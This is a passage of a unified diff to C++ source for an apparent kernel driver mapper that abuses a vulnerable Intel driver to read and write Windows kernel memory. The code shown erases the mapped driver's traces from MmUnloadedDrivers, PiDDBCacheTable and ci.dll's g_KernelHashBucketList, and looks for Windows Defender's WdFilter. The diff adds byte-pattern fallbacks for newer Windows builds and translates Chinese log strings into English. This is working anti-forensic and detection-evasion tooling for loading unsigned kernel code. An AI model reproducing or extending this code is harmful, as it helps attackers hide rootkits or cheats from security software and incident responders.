 			continue;
 
-		if (current_system_handle.HandleValue == device_handle)
+		if ((HANDLE)current_system_handle.HandleValue == device_handle)
 		{
 			object = reinterpret_cast<uint64_t>(current_system_handle.Object);
 			break;
@@ -748,128 +662,179 @@ bool intel_driver::ClearMmUnloadedDrivers(HANDLE device_handle) {
 
 	uint64_t device_object = 0;
 	if (!ReadMemory(device_handle, object + 0x8, &device_object, sizeof(device_object)) || !device_object) {
-		kdmLog(L"[!] 查找device_object失败" << std::endl);
+		kdmLog(L"[!] Failed to find device_object" << std::endl);
 		return false;
 	}
 
 	uint64_t driver_object = 0;
 	if (!ReadMemory(device_handle, device_object + 0x8, &driver_object, sizeof(driver_object)) || !driver_object) {
-		kdmLog(L"[!] 查找driver_object失败" << std::endl);
+		kdmLog(L"[!] Failed to find driver_object" << std::endl);
 		return false;
 	}
 
 	uint64_t driver_section = 0;
 	if (!ReadMemory(device_handle, driver_object + 0x28, &driver_section, sizeof(driver_section)) || !driver_section) {
-		kdmLog(L"[!] 查找driver_section失败" << std::endl);
+		kdmLog(L"[!] Failed to find driver_section" << std::endl);
 		return false;
 	}
 
 	UNICODE_STRING us_driver_base_dll_name = { 0 };
 	if (!ReadMemory(device_handle, driver_section + 0x58, &us_driver_base_dll_name, sizeof(us_driver_base_dll_name)) || us_driver_base_dll_name.Length == 0) {
-		kdmLog(L"[!] 查找驱动名称失败" << std::endl);
+		kdmLog(L"[!] Failed to find driver name" << std::endl);
 		return false;
 	}
 
 	auto unloadedName = std::make_unique<wchar_t[]>((ULONG64)us_driver_base_dll_name.Length / 2ULL + 1ULL);
 	if (!ReadMemory(device_handle, (uintptr_t)us_driver_base_dll_name.Buffer, unloadedName.get(), us_driver_base_dll_name.Length)) {
-		kdmLog(L"[!] 读取驱动名称失败" << std::endl);
+		kdmLog(L"[!] Failed to read driver name" << std::endl);
 		return false;
 	}
 
 	us_driver_base_dll_name.Length = 0;
 
 	if (!WriteMemory(device_handle, driver_section + 0x58, &us_driver_base_dll_name, sizeof(us_driver_base_dll_name))) {
-		kdmLog(L"[!] 写入驱动名称长度失败" << std::endl);
+		kdmLog(L"[!] Failed to write driver name length" << std::endl);
 		return false;
 	}
 
-	kdmLog(L"[+] MmUnloadedDrivers已清理: " << unloadedName << std::endl);
+	kdmLog(L"[+] MmUnloadedDrivers cleaned: " << unloadedName << std::endl);
 	return true;
 }
 
-/**
- * @brief 清理PiDDB缓存表
- * 
- * 从内核的PiDDBCacheTable中删除驱动记录
- */
 bool intel_driver::ClearPiDDBCacheTable(HANDLE device_handle) {
+	std::cout << "[ClearPiDDBCacheTable] Starting for Windows 10 Build 26100..." << std::endl;
 	uint64_t ntoskrnlAddr = utils::GetKernelModuleAddress("ntoskrnl.exe");
+	if (!ntoskrnlAddr) {
+		std::cout << "[ClearPiDDBCacheTable] Failed to find ntoskrnl.exe" << std::endl;
+		return false;
+	}
+	std::cout << "[ClearPiDDBCacheTable] ntoskrnl.exe at: 0x" << std::hex << ntoskrnlAddr << std::dec << std::endl;
 	
-	auto PiDDBLockPtr = FindPatternInSectionAtKernel(device_handle, "PAGE", ntoskrnlAddr, (PUCHAR)"\x8B\xD8\x85\xC0\x0F\x88\x00\x00\x00\x00\x65\x48\x8B\x04\x25\x00\x00\x00\x00\x66\xFF\x88\x00\x00\x00\x00\xB2\x01\x48\x8D\x0D\x00\x00\x00\x00\xE8\x00\x00\x00\x00\x4C\x8B\x00\x24", "xxxxxx????xxxxx????xxx????xxxxx????x????xx?x");
-	auto PiDDBCacheTablePtr = FindPatternInSectionAtKernel(device_handle, "PAGE", ntoskrnlAddr, (PUCHAR)"\x66\x03\xD2\x48\x8D\x0D", "xxxxxx");
+	uintptr_t PiDDBLockPtr = 0;
+	uintptr_t PiDDBCacheTablePtr = 0;
+
+	std::cout << "[ClearPiDDBCacheTable] Trying pattern set 1 (Win10 22H2+)..." << std::endl;
+	PiDDBLockPtr = FindPatternInSectionAtKernel(device_handle, "PAGE", ntoskrnlAddr, 
+		(PUCHAR)"\x48\x8B\x0D\x00\x00\x00\x00\x48\x85\xC9\x0F\x85\x00\x00\x00\x00\x48\x8D\x0D\x00\x00\x00\x00\xE8\x00\x00\x00\x00\xE8", 
+		"xxx????xxxxx????xxx????x????x");
+	if (PiDDBLockPtr) {
+		PiDDBLockPtr += 16;
+		std::cout << "[ClearPiDDBCacheTable] Found PiDDBLock pattern 1 at: 0x" << std::hex << PiDDBLockPtr << std::dec << std::endl;
+	}
 
 	if (!PiDDBLockPtr) {
-		PiDDBLockPtr = FindPatternInSectionAtKernel(device_handle, "PAGE", ntoskrnlAddr, (PUCHAR)"\x48\x8B\x0D\x00\x00\x00\x00\x48\x85\xC9\x0F\x85\x00\x00\x00\x00\x48\x8D\x0D\x00\x00\x00\x00\xE8\x00\x00\x00\x00\xE8", "xxx????xxxxx????xxx????x????x");
+		std::cout << "[ClearPiDDBCacheTable] Trying pattern set 2 (Win10 21H2)..." << std::endl;
+		PiDDBLockPtr = FindPatternInSectionAtKernel(device_handle, "PAGE", ntoskrnlAddr, 
+			(PUCHAR)"\x8B\xD8\x85\xC0\x0F\x88\x00\x00\x00\x00\x65\x48\x8B\x04\x25\x00\x00\x00\x00\x66\xFF\x88\x00\x00\x00\x00\xB2\x01\x48\x8D\x0D\x00\x00\x00\x00\xE8\x00\x00\x00\x00\x4C\x8B\x00\x24", 
+			"xxxxxx????xxxxx????xxx????xxxxx????x????xx?x");
 		if (PiDDBLockPtr) {
-			PiDDBLockPtr += 16;
+			PiDDBLockPtr += 28;
+			std::cout << "[ClearPiDDBCacheTable] Found PiDDBLock pattern 2 at: 0x" << std::hex << PiDDBLockPtr << std::dec << std::endl;
 		}
 	}
-	else {
-		PiDDBLockPtr += 28;
+
+	if (!PiDDBLockPtr) {
+		std::cout << "[ClearPiDDBCacheTable] Trying pattern set 3 (Win11 24H2)..." << std::endl;
+		PiDDBLockPtr = FindPatternInSectionAtKernel(device_handle, "PAGE", ntoskrnlAddr, 
+			(PUCHAR)"\x48\x8D\x0D\x00\x00\x00\x00\xE8\x00\x00\x00\x00\x48\x8B\x0D\x00\x00\x00\x00\x33\xC0", 
+			"xxx????x????xxx????xx");
+		if (PiDDBLockPtr) {
+			std::cout << "[ClearPiDDBCacheTable] Found PiDDBLock pattern 3 at: 0x" << std::hex << PiDDBLockPtr << std::dec << std::endl;
+		}
+	}
+
+	std::cout << "[ClearPiDDBCacheTable] Searching for PiDDBCacheTable..." << std::endl;
+	PiDDBCacheTablePtr = FindPatternInSectionAtKernel(device_handle, "PAGE", ntoskrnlAddr, 
+		(PUCHAR)"\x66\x03\xD2\x48\x8D\x0D", "xxxxxx");
+	if (PiDDBCacheTablePtr) {
+		std::cout << "[ClearPiDDBCacheTable] Found PiDDBCacheTable pattern 1 at: 0x" << std::hex << PiDDBCacheTablePtr << std::dec << std::endl;
 	}
 
 	if (!PiDDBCacheTablePtr) {
-		PiDDBCacheTablePtr = FindPatternInSectionAtKernel(device_handle, "PAGE", ntoskrnlAddr, (PUCHAR)"\x48\x8B\xF9\x33\xC0\x48\x8D\x0D", "xxxxxxxx");
+		std::cout << "[ClearPiDDBCacheTable] Trying PiDDBCacheTable pattern 2..." << std::endl;
+		PiDDBCacheTablePtr = FindPatternInSectionAtKernel(device_handle, "PAGE", ntoskrnlAddr, 
+			(PUCHAR)"\x48\x8B\xF9\x33\xC0\x48\x8D\x0D", "xxxxxxxx");
 		if (PiDDBCacheTablePtr) {
 			PiDDBCacheTablePtr += 2;
+			std::cout << "[ClearPiDDBCacheTable] Found PiDDBCacheTable pattern 2 at: 0x" << std::hex << PiDDBCacheTablePtr << std::dec << std::endl;
+		}
+	}
+
+	if (!PiDDBCacheTablePtr) {
+		std::cout << "[ClearPiDDBCacheTable] Trying PiDDBCacheTable pattern 3 (Win11 24H2)..." << std::endl;
+		PiDDBCacheTablePtr = FindPatternInSectionAtKernel(device_handle, "PAGE", ntoskrnlAddr, 
+			(PUCHAR)"\x48\x8D\x1D\x00\x00\x00\x00\x48\x8B\xCB\xE8\x00\x00\x00\x00\x84\xC0", 
+			"xxx????xxxx????xx");
+		if (PiDDBCacheTablePtr) {
+			std::cout << "[ClearPiDDBCacheTable] Found PiDDBCacheTable pattern 3 at: 0x" << std::hex << PiDDBCacheTablePtr << std::dec << std::endl;
 		}
 	}
 
 	if (!PiDDBLockPtr || !PiDDBCacheTablePtr) {
-		kdmLog(L"[-] 查找PiDDB特征码失败" << std::endl);
+		std::cout << "[ClearPiDDBCacheTable] Failed to find required patterns" << std::endl;
+		std::cout << "[ClearPiDDBCacheTable] PiDDBLockPtr: 0x" << std::hex << PiDDBLockPtr << std::dec << std::endl;
+		std::cout << "[ClearPiDDBCacheTable] PiDDBCacheTablePtr: 0x" << std::hex << PiDDBCacheTablePtr << std::dec << std::endl;
 		return false;
 	}
 
-	kdmLog(L"[+] PiDDBLock地址 0x" << std::hex << PiDDBLockPtr << std::endl);
-	kdmLog(L"[+] PiDDBCacheTable地址 0x" << std::hex << PiDDBCacheTablePtr << std::endl);
+	std::cout << "[ClearPiDDBCacheTable] PiDDBLock address 0x" << std::hex << PiDDBLockPtr << std::dec << std::endl;
+	std::cout << "[ClearPiDDBCacheTable] PiDDBCacheTable address 0x" << std::hex << PiDDBCacheTablePtr << std::dec << std::endl;
 
-	PVOID PiDDBLock = ResolveRelativeAddress((PVOID)PiDDBLockPtr, 3, 7);
-	nt::PRTL_AVL_TABLE PiDDBCacheTable = (nt::PRTL_AVL_TABLE)ResolveRelativeAddress((PVOID)PiDDBCacheTablePtr, 6, 10);
+	PVOID PiDDBLock = ResolveRelativeAddress(device_handle, (PVOID)PiDDBLockPtr, 3, 7);
+	nt::PRTL_AVL_TABLE PiDDBCacheTable = (nt::PRTL_AVL_TABLE)ResolveRelativeAddress(device_handle, (PVOID)PiDDBCacheTablePtr, 6, 10);
+
+	if (!PiDDBLock || !PiDDBCacheTable) {
+		std::cout << "[ClearPiDDBCacheTable] Failed to resolve addresses" << std::endl;
+		return false;
+	}
+
+	std::cout << "[ClearPiDDBCacheTable] Resolved PiDDBLock: 0x" << std::hex << (uintptr_t)PiDDBLock << std::dec << std::endl;
+	std::cout << "[ClearPiDDBCacheTable] Resolved PiDDBCacheTable: 0x" << std::hex << (uintptr_t)PiDDBCacheTable << std::dec << std::endl;
 
 	if (!ExAcquireResourceExclusiveLite(device_handle, PiDDBLock, true)) {
-		kdmLog(L"[-] 无法锁定PiDDBCacheTable" << std::endl);
+		std::cout << "[ClearPiDDBCacheTable] Failed to lock PiDDBCacheTable" << std::endl;
 		return false;
 	}
-	kdmLog(L"[+] PiDDBLock已锁定" << std::endl);
+	std::cout << "[ClearPiDDBCacheTable] PiDDBLock locked" << std::endl;
 
 	auto n = GetDriverNameW();
 	auto timestamp = portable_executable::GetNtHeaders((void*)intel_driver_resource::driver)->FileHeader.TimeDateStamp;
 
 	nt::PiDDBCacheEntry* pFoundEntry = (nt::PiDDBCacheEntry*)LookupEntry(device_handle, PiDDBCacheTable, timestamp, n.c_str());
 	if (pFoundEntry == nullptr) {
-		kdmLog(L"[-] 在缓存中未找到" << std::endl);
+		kdmLog(L"[-] Not found in cache" << std::endl);
 		ExReleaseResourceLite(device_handle, PiDDBLock);
 		return false;
 	}
 
 	PLIST_ENTRY prev;
 	if (!ReadMemory(device_handle, (uintptr_t)pFoundEntry + (offsetof(struct nt::_PiDDBCacheEntry, List.Blink)), &prev, sizeof(_LIST_ENTRY*))) {
-		kdmLog(L"[-] 无法获取前一节点" << std::endl);
+		kdmLog(L"[-] Failed to get previous node" << std::endl);
 		ExReleaseResourceLite(device_handle, PiDDBLock);
 		return false;
 	}
 	PLIST_ENTRY next;
 	if (!ReadMemory(device_handle, (uintptr_t)pFoundEntry + (offsetof(struct nt::_PiDDBCacheEntry, List.Flink)), &next, sizeof(_LIST_ENTRY*))) {
-		kdmLog(L"[-] 无法获取下一节点" << std::endl);
+		kdmLog(L"[-] Failed to get next node" << std::endl);
 		ExReleaseResourceLite(device_handle, PiDDBLock);
 		return false;
 	}
 
-	kdmLog(L"[+] 找到表项 = 0x" << std::hex << pFoundEntry << std::endl);
+	kdmLog(L"[+] Found entry = 0x" << std::hex << pFoundEntry << std::endl);
 
 	if (!WriteMemory(device_handle, (uintptr_t)prev + (offsetof(struct _LIST_ENTRY, Flink)), &next, sizeof(_LIST_ENTRY*))) {
-		kdmLog(L"[-] 无法设置下一节点" << std::endl);
+		kdmLog(L"[-] Failed to set next node" << std::endl);
 		ExReleaseResourceLite(device_handle, PiDDBLock);
 		return false;
 	}
 	if (!WriteMemory(device_handle, (uintptr_t)next + (offsetof(struct _LIST_ENTRY, Blink)), &prev, sizeof(_LIST_ENTRY*))) {
-		kdmLog(L"[-] 无法设置前一节点" << std::endl);
+		kdmLog(L"[-] Failed to set previous node" << std::endl);
 		ExReleaseResourceLite(device_handle, PiDDBLock);
 		return false;
 	}
 
 	if (!RtlDeleteElementGenericTableAvl(device_handle, PiDDBCacheTable, pFoundEntry)) {
-		kdmLog(L"[-] 无法从PiDDBCacheTable删除" << std::endl);
+		kdmLog(L"[-] Failed to delete from PiDDBCacheTable" << std::endl);
 		ExReleaseResourceLite(device_handle, PiDDBLock);
 		return false;
 	}
@@ -883,58 +848,107 @@ bool intel_driver::ClearPiDDBCacheTable(HANDLE device_handle) {
 
 	ExReleaseResourceLite(device_handle, PiDDBLock);
 
-	kdmLog(L"[+] PiDDBCacheTable已清理" << std::endl);
+	kdmLog(L"[+] PiDDBCacheTable cleaned" << std::endl);
 
 	return true;
 }
 
-/**
- * @brief 清理内核哈希桶列表
- * 
- * 从内核的g_KernelHashBucketList中删除驱动记录
- */
 bool intel_driver::ClearKernelHashBucketList(HANDLE device_handle) {
+	std::cout << "[ClearKernelHashBucketList] Starting for Windows 10 Build 26100..." << std::endl;
 	uint64_t ci = utils::GetKernelModuleAddress("ci.dll");
 	if (!ci) {
-		kdmLog(L"[-] 无法找到ci.dll模块地址" << std::endl);
+		std::cout << "[ClearKernelHashBucketList] Failed to find ci.dll module address" << std::endl;
+		return false;
+	}
+	std::cout << "[ClearKernelHashBucketList] ci.dll found at: 0x" << std::hex << ci << std::dec << std::endl;
+
+	uintptr_t sig = 0;
+	uintptr_t sig2 = 0;
+
+	std::cout << "[ClearKernelHashBucketList] Trying g_KernelHashBucketList pattern 1 (Win10 22H2+)..." << std::endl;
+	sig = FindPatternInSectionAtKernel(device_handle, "PAGE", ci, 
+		PUCHAR("\x48\x8B\x1D\x00\x00\x00\x00\xEB\x00\xF7\x43\x40\x00\x20\x00\x00"), 
+		"xxx????x?xxxxxxx");
+	if (sig) {
+		std::cout << "[ClearKernelHashBucketList] Found pattern 1 at: 0x" << std::hex << sig << std::dec << std::endl;
+	}
+
+	if (!sig) {
+		std::cout << "[ClearKernelHashBucketList] Trying g_KernelHashBucketList pattern 2 (Win11 24H2)..." << std::endl;
+		sig = FindPatternInSectionAtKernel(device_handle, "PAGE", ci, 
+			PUCHAR("\x48\x8B\x05\x00\x00\x00\x00\x48\x85\xC0\x75\x00\x48\x8D\x0D"), 
+			"xxx????xxxx?xxx");
+		if (sig) {
+			std::cout << "[ClearKernelHashBucketList] Found pattern 2 at: 0x" << std::hex << sig << std::dec << std::endl;
+		}
+	}
+
+	if (!sig) {
+		std::cout << "[ClearKernelHashBucketList] Trying g_KernelHashBucketList pattern 3 (Win10 21H2)..." << std::endl;
+		sig = FindPatternInSectionAtKernel(device_handle, "PAGE", ci, 
+			PUCHAR("\x4C\x8B\x35\x00\x00\x00\x00\xEB\x00\xF7\x46\x40\x00\x20\x00\x00"), 
+			"xxx????x?xxxxxxx");
+		if (sig) {
+			std::cout << "[ClearKernelHashBucketList] Found pattern 3 at: 0x" << std::hex << sig << std::dec << std::endl;
+		}
+	}
+
+	if (!sig) {
+		std::cout << "[ClearKernelHashBucketList] Failed to find g_KernelHashBucketList pattern" << std::endl;
+		std::cout << "[ClearKernelHashBucketList] This may not exist on this Windows version - SKIPPING" << std::endl;
 		return false;
 	}
 
-	auto sig = FindPatternInSectionAtKernel(device_handle, "PAGE", ci, PUCHAR("\x48\x8B\x1D\x00\x00\x00\x00\xEB\x00\xF7\x43\x40\x00\x20\x00\x00"), "xxx????x?xxxxxxx");
-	if (!sig) {
-		kdmLog(L"[-] 无法找到g_KernelHashBucketList" << std::endl);
-		return false;
+	std::cout << "[ClearKernelHashBucketList] Searching for g_HashCacheLock pattern..." << std::endl;
+	sig2 = FindPatternAtKernel(device_handle, (uintptr_t)sig - 100, 100, PUCHAR("\x48\x8D\x0D"), "xxx");
+	if (sig2) {
+		std::cout << "[ClearKernelHashBucketList] Found g_HashCacheLock at: 0x" << std::hex << sig2 << std::dec << std::endl;
 	}
-	auto sig2 = FindPatternAtKernel(device_handle, (uintptr_t)sig - 50, 50, PUCHAR("\x48\x8D\x0D"), "xxx");
+
 	if (!sig2) {
-		kdmLog(L"[-] 无法找到g_HashCacheLock" << std::endl);
+		std::cout << "[ClearKernelHashBucketList] Trying alternative g_HashCacheLock pattern..." << std::endl;
+		sig2 = FindPatternAtKernel(device_handle, (uintptr_t)sig - 200, 200, PUCHAR("\x48\x8D\x1D"), "xxx");
+		if (sig2) {
+			std::cout << "[ClearKernelHashBucketList] Found alt g_HashCacheLock at: 0x" << std::hex << sig2 << std::dec << std::endl;
+		}
+	}
+
+	if (!sig2) {
+		std::cout << "[ClearKernelHashBucketList] Failed to find g_HashCacheLock pattern" << std::endl;
 		return false;
 	}
-	const auto g_KernelHashBucketList = ResolveRelativeAddress((PVOID)sig, 3, 7);
-	const auto g_HashCacheLock = ResolveRelativeAddress((PVOID)sig2, 3, 7);
+	
+	std::cout << "[ClearKernelHashBucketList] Resolving addresses..." << std::endl;
+	
+	const auto g_KernelHashBucketList = ResolveRelativeAddress(device_handle, (PVOID)sig, 3, 7);
+	std::cout << "[ClearKernelHashBucketList] g_KernelHashBucketList: 0x" << std::hex << g_KernelHashBucketList << std::dec << std::endl;
+	
+	const auto g_HashCacheLock = ResolveRelativeAddress(device_handle, (PVOID)sig2, 3, 7);
+	std::cout << "[ClearKernelHashBucketList] g_HashCacheLock: 0x" << std::hex << g_HashCacheLock << std::dec << std::endl;
+
 	if (!g_KernelHashBucketList || !g_HashCacheLock)
 	{
-		kdmLog(L"[-] 无法找到g_HashCache相对地址" << std::endl);
+		std::cout << "[ClearKernelHashBucketList] Failed to resolve addresses" << std::endl;
 		return false;
 	}
 
-	kdmLog(L"[+] g_KernelHashBucketList地址 0x" << std::hex << g_KernelHashBucketList << std::endl);
-
+	std::cout << "[ClearKernelHashBucketList] Acquiring lock..." << std::endl;
+	std::cout.flush();
 	if (!ExAcquireResourceExclusiveLite(device_handle, g_HashCacheLock, true)) {
-		kdmLog(L"[-] 无法锁定g_HashCacheLock" << std::endl);
+		std::cout << "[ClearKernelHashBucketList] Failed to acquire lock" << std::endl;
 		return false;
 	}
-	kdmLog(L"[+] g_HashCacheLock已锁定" << std::endl);
+	std::cout << "[ClearKernelHashBucketList] Lock acquired successfully" << std::endl;
 
 	nt::HashBucketEntry* prev = (nt::HashBucketEntry*)g_KernelHashBucketList;
 	nt::HashBucketEntry* entry = 0;
 	if (!ReadMemory(device_handle, (uintptr_t)prev, &entry, sizeof(entry))) {
-		kdmLog(L"[-] 读取g_KernelHashBucketList第一个节点失败！" << std::endl);
+		kdmLog(L"[-] Failed to read g_KernelHashBucketList first node!" << std::endl);
 		ExReleaseResourceLite(device_handle, g_HashCacheLock);
 		return false;
 	}
 	if (!entry) {
-		kdmLog(L"[!] g_KernelHashBucketList为空！" << std::endl);
+		kdmLog(L"[!] g_KernelHashBucketList is empty!" << std::endl);
 		ExReleaseResourceLite(device_handle, g_HashCacheLock);
 		return true;
 	}
@@ -947,7 +961,7 @@ bool intel_driver::ClearKernelHashBucketList(HANDLE device_handle) {
 
 		USHORT wsNameLen = 0;
 		if (!ReadMemory(device_handle, (uintptr_t)entry + offsetof(nt::HashBucketEntry, DriverName.Length), &wsNameLen, sizeof(wsNameLen)) || wsNameLen == 0) {
-			kdmLog(L"[-] 读取g_KernelHashBucketList节点文本长度失败！" << std::endl);
+			kdmLog(L"[-] Failed to read g_KernelHashBucketList node text length!" << std::endl);
 			ExReleaseResourceLite(device_handle, g_HashCacheLock);
 			return false;
 		}
@@ -955,47 +969,47 @@ bool intel_driver::ClearKernelHashBucketList(HANDLE device_handle) {
 		if (expected_len == wsNameLen) {
 			wchar_t* wsNamePtr = 0;
 			if (!ReadMemory(device_handle, (uintptr_t)entry + offsetof(nt::HashBucketEntry, DriverName.Buffer), &wsNamePtr, sizeof(wsNamePtr)) || !wsNamePtr) {
-				kdmLog(L"[-] 读取g_KernelHashBucketList节点文本指针失败！" << std::endl);
+				kdmLog(L"[-] Failed to read g_KernelHashBucketList node text pointer!" << std::endl);
 				ExReleaseResourceLite(device_handle, g_HashCacheLock);
 				return false;
 			}
 
 			auto wsName = std::make_unique<wchar_t[]>((ULONG64)wsNameLen / 2ULL + 1ULL);
 			if (!ReadMemory(device_handle, (uintptr_t)wsNamePtr, wsName.get(), wsNameLen)) {
-				kdmLog(L"[-] 读取g_KernelHashBucketList节点文本失败！" << std::endl);
+				kdmLog(L"[-] Failed to read g_KernelHashBucketList node text!" << std::endl);
 				ExReleaseResourceLite(device_handle, g_HashCacheLock);
 				return false;
 			}
 
 			size_t find_result = std::wstring(wsName.get()).find(wdname);
 			if (find_result != std::wstring::npos) {
-				kdmLog(L"[+] 在g_KernelHashBucketList中找到: " << std::wstring(&wsName[find_result]) << std::endl);
+				kdmLog(L"[+] Found in g_KernelHashBucketList: " << std::wstring(&wsName[find_result]) << std::endl);
 				nt::HashBucketEntry* Next = 0;
 				if (!ReadMemory(device_handle, (uintptr_t)entry, &Next, sizeof(Next))) {
-					kdmLog(L"[-] 读取g_KernelHashBucketList下一节点指针失败！" << std::endl);
+					kdmLog(L"[-] Failed to read g_KernelHashBucketList next node pointer!" << std::endl);
 					ExReleaseResourceLite(device_handle, g_HashCacheLock);
 					return false;
 				}
 
 				if (!WriteMemory(device_handle, (uintptr_t)prev, &Next, sizeof(Next))) {
-					kdmLog(L"[-] 写入g_KernelHashBucketList前一节点指针失败！" << std::endl);
+					kdmLog(L"[-] Failed to write g_KernelHashBucketList previous node pointer!" << std::endl);
 					ExReleaseResourceLite(device_handle, g_HashCacheLock);
 					return false;
 				}
 
 				if (!FreePool(device_handle, (uintptr_t)entry)) {
-					kdmLog(L"[-] 清理g_KernelHashBucketList节点内存失败！" << std::endl);
+					kdmLog(L"[-] Failed to free g_KernelHashBucketList node memory!" << std::endl);
 					ExReleaseResourceLite(device_handle, g_HashCacheLock);
 					return false;
 				}
-				kdmLog(L"[+] g_KernelHashBucketList已清理" << std::endl);
+				kdmLog(L"[+] g_KernelHashBucketList cleaned" << std::endl);
 				ExReleaseResourceLite(device_handle, g_HashCacheLock);
 				return true;
 			}
 		}
 		prev = entry;
 		if (!ReadMemory(device_handle, (uintptr_t)entry, &entry, sizeof(entry))) {
-			kdmLog(L"[-] 读取g_KernelHashBucketList下一节点失败！" << std::endl);
+			kdmLog(L"[-] Failed to read g_KernelHashBucketList next node!" << std::endl);
 			ExReleaseResourceLite(device_handle, g_HashCacheLock);
 			return false;
 		}
@@ -1005,27 +1019,17 @@ bool intel_driver::ClearKernelHashBucketList(HANDLE device_handle) {
 	return false;
 }
 
-/**
- * @brief 清理WdFilter驱动列表
- * 
- * 从Windows Defender过滤驱动列表中删除记录
- */
 bool intel_driver::ClearWdFilterDriverList(HANDLE device_handle) {
 	auto WdFilter = utils::GetKernelModuleAddress("WdFilter.sys");
 	if (!WdFilter) {
-		kdmLog(L"[+] WdFilter.sys未加载，跳过清理" << std::endl);
+		kdmLog(L"[+] WdFilter.sys not loaded, skipping cleanup" << std::endl);
 		return true;
 	}
 
-	kdmLog(L"[+] WdFilter.sys已找到，库模式中ClearWdFilterDriverList未实现" << std::endl);
+	kdmLog(L"[+] WdFilter.sys found, ClearWdFilterDriverList not implemented in library mode" << std::endl);
 	return true;
 }
 
-/**
- * @brief 分配独立页面内存
- * 
- * 在内核中分配具有独立页面的可执行内存
- */
 uint64_t intel_driver::MmAllocateIndependentPagesEx(HANDLE device_handle, uint32_t size) {
 	if (!size)
 		return 0;
@@ -1033,7 +1037,7 @@ uint64_t intel_driver::MmAllocateIndependentPagesEx(HANDLE device_handle, uint32
 	uint64_t kernel_MmAllocateIndependentPagesEx = GetKernelModuleExport(device_handle, utils::GetKernelModuleAddress("ntoskrnl.exe"), "MmAllocateIndependentPagesEx");
 
 	if (!kernel_MmAllocateIndependentPagesEx) {
-		kdmLog(L"[!] 查找MmAllocateIndependentPagesEx失败，使用AllocatePool" << std::endl);
+		kdmLog(L"[!] Failed to find MmAllocateIndependentPagesEx, using AllocatePool" << std::endl);
 		return AllocatePool(device_handle, nt::POOL_TYPE::NonPagedPool, size);
 	}
 
@@ -1044,11 +1048,6 @@ uint64_t intel_driver::MmAllocateIndependentPagesEx(HANDLE device_handle, uint32
 	return allocated_pages;
 }
 
-/**
- * @brief 释放独立页面内存
- * 
- * 释放之前分配的独立页面内存
- */
 bool intel_driver::MmFreeIndependentPages(HANDLE device_handle, uint64_t address, uint32_t size) {
 	if (!address)
 		return false;
@@ -1056,7 +1055,7 @@ bool intel_driver::MmFreeIndependentPages(HANDLE device_handle, uint64_t address
 	uint64_t kernel_MmFreeIndependentPages = GetKernelModuleExport(device_handle, utils::GetKernelModuleAddress("ntoskrnl.exe"), "MmFreeIndependentPages");
 
 	if (!kernel_MmFreeIndependentPages) {
-		kdmLog(L"[!] 查找MmFreeIndependentPages失败，使用FreePool" << std::endl);
+		kdmLog(L"[!] Failed to find MmFreeIndependentPages, using FreePool" << std::endl);
 		return FreePool(device_handle, address);
 	}
 
@@ -1064,11 +1063,6 @@ bool intel_driver::MmFreeIndependentPages(HANDLE device_handle, uint64_t address
 	return CallKernelFunction(device_handle, &result, kernel_MmFreeIndependentPages, address, size);
 }
 
-/**
- * @brief 设置页面保护属性
- * 
- * 修改内核内存页面的保护属性
- */
 BOOLEAN intel_driver::MmSetPageProtection(HANDLE device_handle, uint64_t address, uint32_t size, ULONG new_protect) {
 	if (!address)
 		return FALSE;
@@ -1076,7 +1070,7 @@ BOOLEAN intel_driver::MmSetPageProtection(HANDLE device_handle, uint64_t address
 	uint64_t kernel_MmSetPageProtection = GetKernelModuleExport(device_handle, utils::GetKernelModuleAddress("ntoskrnl.exe"), "MmSetPageProtection");
 
 	if (!kernel_MmSetPageProtection) {
-		kdmLog(L"[!] 查找MmSetPageProtection失败" << std::endl);
+		kdmLog(L"[!] Failed to find MmSetPageProtection" << std::endl);
 		return FALSE;
 	}
 
